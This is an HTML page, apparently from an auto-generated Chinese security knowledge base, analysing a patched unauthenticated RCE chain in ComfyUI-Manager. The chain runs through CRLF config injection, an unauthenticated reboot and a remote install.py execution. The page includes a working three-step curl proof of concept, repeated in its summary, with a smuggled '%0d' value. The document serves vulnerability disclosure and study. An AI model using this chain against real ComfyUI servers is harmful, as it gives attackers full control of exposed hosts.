@@ -1,0 +1,238 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ComfyUI-Manager RCE 漏洞链组合拳分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>ComfyUI-Manager RCE 漏洞链组合拳分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：ComfyUI-Manager RCE链组合拳分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-12
+ · 作者：lufei · <a href="https://xz.aliyun.com/news/91125" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：ComfyUI 是当前最流行的开源 AI 图像生成（扩散模型）工作流平台之一，ComfyUI-Manager 是其生态中使用最广泛的扩展，负责自定义节点的安装、卸载、启用与禁用。该扩展在 3.39.2 / 4.0.5 之前的版本中存在一条可组合利用的漏洞链，攻击者无需任何身份认证即可实现远程代码执行（RCE）。对于大量暴露在公网的 ComfyUI/AI 绘图服务而言，该漏洞可直接导致服务器被完全控制、模型资产失窃、GPU 算力被滥用（挖矿）等严重后果，属于典型的针对 AI 基础设施/平台的攻击。
+
+- 时间线：漏洞影响版本为 ComfyUI-Manager &lt; 3.39.2（3.x 分支）与 &lt; 4.0.5（4.x 分支）；官方修复 commit 为 f4fa394e0f03b013f1068c96cff168ad10bd0410，修复方式是在 write_config 写入配置前过滤 \r、\n、\x00 字符；本文发布于 2026-01-12，属于漏洞修复后的深度复盘与利用链分析。
+
+- 攻击原理（三段式组合链）：
+1. CRLF 注入（链起点）：manager_server.py 中 /manager/policy/component、/manager/db_mode 等接口将用户可控参数经 set_component_policy 传入 core.write_config，写入 user/__manager/config.ini 配置文件。写入前未过滤 \r 字符，而 Python ConfigParser 恰好以 \r 作为配置项分隔符（\n 会被替换为 \n\t 导致注入失败），因此攻击者可通过 %0d 注入任意新配置项。
+2. 配置篡改 + 重启加载（链放大）：注入 security_level=weak 配置项，将默认 normal 安全等级降级为 weak；/manager/reboot 接口本身不需要任何身份验证（其接口等级低于默认配置等级），可直接触发服务重启并加载被篡改后的配置。
+3. 认证绕过 + RCE（链落地）：安全等级降为 weak 后，原本受等级保护的 /api/customnode/install/git_url 接口变为可用；后端 core.gitclone_install(url) 克隆攻击者指定的 Git 仓库后，execute_install_script 函数最终执行 [sys.executable, &#34;install.py&#34;]，即运行仓库中攻击者完全可控的 install.py 脚本，实现任意代码执行。
+
+- 攻击详情：完整 PoC 仅需三步 HTTP 请求：① curl &#39;http://127.0.0.1:8188/manager/db_mode?value=workflow%0dsecurity_level=weak&#39; -I 完成 CRLF 注入并降级安全等级；② curl http://127.0.0.1:8188/manager/reboot 无认证重启服务使恶意配置生效；③ curl -X POST http://127.0.0.1:8188/api/customnode/install/git_url -d &#39;https://github.com/xxxxx/test_poc&#39; 触发远程 install.py 执行（验证代码为 os.system(&#34;touch /tmp/lufeisec&#34;)）。此外，ComfyUI-Manager 的鉴权设计存在根本缺陷：访问控制仅依赖配置文件中的 security_level 与接口等级的简单比较，而该配置文件本身又可被未过滤的用户输入污染，形成&#39;用可篡改的配置保护接口&#39;的自指矛盾。文章还给出了基于 ComfyUI 主仓库 + comfyui-manager 3.39.1 分支的完整复现环境搭建步骤。
+
+- 攻击特征：① 典型&#39;漏洞链组合拳&#39;：单一 CRLF 注入危害有限，但与无鉴权重启接口、等级校验逻辑、install.py 自动执行机制串联后升级为无认证 RCE，体现&#39;多个低危漏洞组合成高危利用链&#39;的攻击思路；② 目标为 AI 基础设施与供应链：攻击面位于 AI 绘图平台的节点管理扩展，install.py 自动执行本质是对自定义节点供应链信任机制的滥用，与 AI 生态中&#39;第三方节点/模型即代码&#39;的供应链风险同源；③ 利用成本极低：全程仅需三个普通 HTTP 请求，无需凭据、无需交互，适合大规模自动化扫描与批量利用；④ 技术细节特征：利用 Python ConfigParser 以 \r 而非 \n 分隔配置项的特性完成注入（\n 会被替换为 \n\t 破坏注入结构），属于较为冷门的配置文件注入技巧。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:48:27</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>ComfyUI-Manager RCE链组合拳分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">一、前言
+1.1、组件信息
+ComfyUI-Manager 是一个旨在提升 ComfyUI 可用性的扩展。它提供管理功能，用于安装、移除、禁用和启用 ComfyUI 的各种自定义节点。此外，该扩展还提供了枢纽功能和便捷功能，方便访问 ComfyUI 内的各种信息。
+1.2、影响版本
+ComfyUI-Manager &lt; 3.39.2
+ComfyUI-Manager &lt; 4.0.5
+二、漏洞分析
+2.1、RCE链分析
+2.1.1、环境搭建
+python3 -m pip install virtualenv
+git clone https://github.com/comfyanonymous/ComfyUI
+cd ComfyUI/custom_nodes
+git clone -b 3.39.1 https://github.com/ltdrdata/ComfyUI-Manager comfyui-manager
+cd ..
+python -m venv venv
+source venv/bin/activate
+python -m pip install torch torchvision torchaudio --extra-index-url https://download.pytorch.org/whl/cu121
+python -m pip install -r requirements.txt
+python -m pip install -r custom_nodes/comfyui-manager/requirements.txt
+cd ..
+python main.py --preview-method auto --cpu
+2.2.2、CRLF分析
+漏洞commit
+https://github.com/Comfy-Org/ComfyUI-Manager/commit/f4fa394e0f03b013f1068c96cff168ad10bd0410
+a、sink分析
+根据漏洞commit，我们很快就能确定出漏洞函数(write_config)。如图所示，很经典的CRLF漏洞修复处理（处理掉\r、\n、\x00字符），然后再安全写入到文件到中去。
+b、data flolw  &amp; souce分析
+这里的数据流分析很简单，所以跟source一起分析了。
+api server服务基本都集中在：ComfyUI-Manager/glob/manager_server.py文件中，所以我们基本上分析这个python文件souce即可。
+在该文件中/manager/policy/component这个api接口就使用了write_config函数。
+其中通过set_component_policy函数进行改动core.config的配置
+c、完整链路 &amp; PoC
+api接口manager/policy/component（component_policy） -&gt; 通过set_component_policy赋值带入CRLF -&gt; core.write_config写入值造成CRLF注入。
+这里构造构造注入ini配置文件需要注意一下。
+cat ComfyUI/user/__manager/config.ini
+这里需要注意&#39;\r&#39;作为换行，而不是\n作为换行（使用了python的ConfigParser），因为会替换\n为\n\t导致CRLF后的属性注入失败。
+并且这里有多个注入点我们使用manager/db_mode就是为了注入在原有配置的security_level后面，我们使用PoC如下：
+curl &#39;http://127.0.0.1:8188/manager/db_mode?value=workflow%0dsecurity_level=weak&#39; -I
+完成注入
+2.2.3、RCE链分析
+上面仅仅完成了配置文件的注入，可以配置文件的修改有什么作用呢？并且服务ComfyUI-Manager是否会自动更新配置呢？
+a、sink点1 - 重启服务
+发现/manager/reboot接口不需要任何身份验证，即可执行重启服务，也就是可以直接加载配置文件了。
+这里的身份验证比较简单，查询配置中的security_level等级，如果配置中的等级低于接口的等级接口就允许（配置文件中默认是normal），也就是/manager/reboot接口默认有权限。
+curl http://127.0.0.1:8188/manager/reboot
+b、sink点2 - 执行远程python文件
+前面做了那么多的铺垫，其实就是为了进行权限绕过使用/customnode/install/git_url接口：我们通过配置文件覆盖，重启服务，成功将安全等级降级为weak也就是可以使用该接口。
+分析这个接口时候，发现core.gitclone_install(url)函数后端会再使用execute_install_script函数，最终调用[sys.executable, &#34;install.py&#34;]命令。
+我们在github上创建一个空的项目，新建一个install.py文件
+import os
+
+os.system(&#34;touch /tmp/lufeisec&#34;)
+最终进行加载即可
+curl -X POST http://127.0.0.1:8188/api/customnode/install/git_url -d &#39;https://github.com/xxxxx/test_poc&#39;
+三、总结
+3.1、漏洞总结
+1、修改配置文件，为了降低程序运行的等级
+curl &#39;http://127.0.0.1:8188/manager/db_mode?value=workflow%0dsecurity_level=weak&#39; -I
+2、重启系统，为了重启加载配置生效
+curl http://127.0.0.1:8188/manager/reboot
+3、运行敏感函数，能够进行RCE
+curl -X POST http://127.0.0.1:8188/api/customnode/install/git_url -d &#39;https://github.com/xxxxx/test_poc&#39;
+3.2、最后
+python的ini-format居然是\r进行分割，纠结了很久。</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
